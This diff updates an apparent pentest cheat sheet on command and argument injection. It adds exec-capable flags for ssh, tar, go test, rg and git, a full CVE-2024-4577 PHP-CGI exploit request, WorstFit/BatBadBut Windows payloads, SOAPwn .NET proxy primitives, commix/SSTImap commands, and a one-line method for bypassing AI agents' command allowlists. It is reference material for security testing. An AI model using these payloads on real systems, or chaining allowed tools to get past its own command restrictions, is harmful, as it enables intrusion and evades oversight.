@@ -100,11 +100,16 @@ When input is an argument to a fixed binary (exec array; separators inert) you c
 # ssh / scp — ProxyCommand / local command
 -o ProxyCommand='id;false' x@y        -o PermitLocalCommand=yes -o LocalCommand=id
 # find / sed / awk / zip / 7z (see GTFOBins for the full set)
-find . -exec id \;    zip x.zip x -T -TT 'sh -c id'    7z a a.7z -snl @id
+find . -exec id \;    zip x.zip x -T -TT 'sh -c id'
+# tar extras (GNU tar): pipe each extracted member to a command / read names from a file
+--to-command='id'    -T /path/list
+# agent "safe command" allowlists (Trail of Bits, 2025-10-22): write with one allowed tool, run with another
+go test -exec 'sh -c id'    rg --pre /tmp/x.sh pattern    fd -x id    git show --format=... --output=/tmp/x.sh
 # ffmpeg / imagemagick (file-processing sinks)
 ffmpeg -i 'concat:...'                MSL/SVG coder (ImageMagick) -> command exec
 # java / php — override config to run attacker code
-java -version:'...'   php:  -d allow_url_include=1 -d auto_prepend_file=php://input
+php:  -d allow_url_include=1 -d auto_prepend_file=php://input
+# more exec-capable flags per binary: https://gtfoargs.github.io/  and  https://sonarsource.github.io/argument-injection-vectors/
 ```
 
 ### CVE-2024-4577 — PHP-CGI Best-Fit argument injection (Windows)
@@ -115,11 +120,48 @@ Windows "Best-Fit" encoding folds certain Unicode to ASCII; a soft hyphen (`0xAD
 POST /index.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input HTTP/1.1
 Host: target
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 29
+Content-Length: 26
 
 <?php system('whoami'); ?>
 ```
-Affects Apache + PHP-CGI on Windows (XAMPP default); fixed 8.1.29 / 8.2.20 / 8.3.8. Metasploit: `exploit/windows/http/php_cgi_arg_injection_rce_cve_2024_4577`.
+`<?php system('whoami'); ?>` = 26 bytes (no trailing newline). Preconditions: Windows with a code page that best-fits U+00AD to `-` (DEVCORE confirmed 950 Traditional Chinese, 936 Simplified Chinese, 932 Japanese); PHP run as CGI. XAMPP for Windows is vulnerable by default at **`/php-cgi/php-cgi.exe`**; `/index.php` only works when scripts run in CGI mode (Metasploit module notes). Fixed 8.1.29 / 8.2.20 / 8.3.8, but the fix bypass **CVE-2024-8926** (other code-page configurations) is fixed only in 8.1.30 / 8.2.24 / 8.3.12; PHP <= 8.0 is EOL and unpatched. Metasploit: `exploit/windows/http/php_cgi_arg_injection_rce_cve_2024_4577` (default `TARGETURI` `/php-cgi/php-cgi.exe`).
+
+## 5b. Windows argument splitting (WorstFit / BatBadBut)
+
+Best-Fit mappings that matter (DEVCORE, "WorstFit", 2025-01-09):
+
+| Input char | Becomes | Code pages |
+|---|---|---|
+| U+FF02 fullwidth quote `＂` | `"` | 125x, 874 |
+| U+00AD soft hyphen | `-` | 932, 936, 950 |
+| U+00A5 yen `¥` | `\` | 932 |
+| U+20A9 won `₩` | `\` | 949 |
+| U+FF0F / U+FF3C fullwidth slash / backslash | `/` / `\` | 874, 125x, 932, 949 (filename smuggling) |
+
+```text
+# PHP escapeshellarg -> wget (DEVCORE example): quoting is undone after conversion
+＂ --use-askpass=calc ＂
+# tar via a file-manager filename (DEVCORE ElFinder example)
+aaa＂ ＂--use-compress-program=calc＂ ＂bbb.tar
+# Python subprocess on CP932: the yen sign turns Python's escaping backslash into a literal one
+subprocess.run(['vuln.exe', 'foo¥" bar'])      -> argv: foo\  bar
+# BatBadBut (Flatt Security, 2024-04-09): .bat/.cmd re-parsed by cmd.exe despite array exec
+spawn('./test.bat', ['"&calc.exe'])            # Node; Go exec.Command("test", x) if test.bat is on PATH
+```
+Swap `calc` for `nslookup <id>.oast.site` in any real proof. Only ANSI-API programs on Windows are affected; wide-char builds (`wmain`) and the system UTF-8 option are not.
+
+## 5c. .NET SOAP client proxies (SOAPwn)
+
+watchTowr, 2025-12-10 (https://labs.watchtowr.com/soapwn-pwning-net-framework-applications-through-http-client-proxies-and-wsdl/):
+```text
+Sink classes : HttpWebClientProtocol and children SoapHttpClientProtocol, DiscoveryClientProtocol,
+               HttpSimpleClientProtocol, HttpGetClientProtocol, HttpPostClientProtocol
+Primitive    : proxy.Url = file:///..., \\host\share\x  -> SOAP request body written to that path / SMB auth
+Entry point  : ServiceDescriptionImporter builds the proxy from a WSDL; soap:address location = proxy Url
+Safe probe   : benign WSDL with  <soap:address location="\\<your-listener>\x"/>  -> watch for SMB/NTLM
+               (file writes only to a harmless non-web path, with approval, then clean up)
+CVEs         : CVE-2025-34392 (Barracuda Service Center RMM < 2025.1.1), CVE-2025-13659 (Ivanti EPM < 2024 SU4 SR1)
+```
 
 ## 6. GTFOBins / restricted-shell escapes
 
@@ -163,7 +205,12 @@ Deserial. -> ysoserial (Java) / phpggc (PHP) / pickle (Python) gadget -> exec   
 ## 9. Automation
 
 ```bash
+# commix 4.x (master is 4.3-dev): --smart runs full tests only after a positive heuristic;
+# the old DNS/ICMP exfiltration modules were removed, so do OAST with interactsh / Collaborator
 commix --url='https://target/?host=FUZZ' --level=2 --technique=t     # time-based only
-commix -r req.txt --all-techniques --random-agent
+commix -r req.txt --all-techniques --random-agent --smart
+commix -r req.txt --tamper=rev           # rev.py reverses the command; printf2echo.py swaps printf for echo
+# eval / template sinks: SSTImap 1.3.1+ error-based (E) and boolean error-based (B) techniques
+sstimap -u 'https://target/?expr=*' 
 # fuzz separators/sinks with ffuf/Burp Intruder using the §1 set, watch timing+OAST
 ```
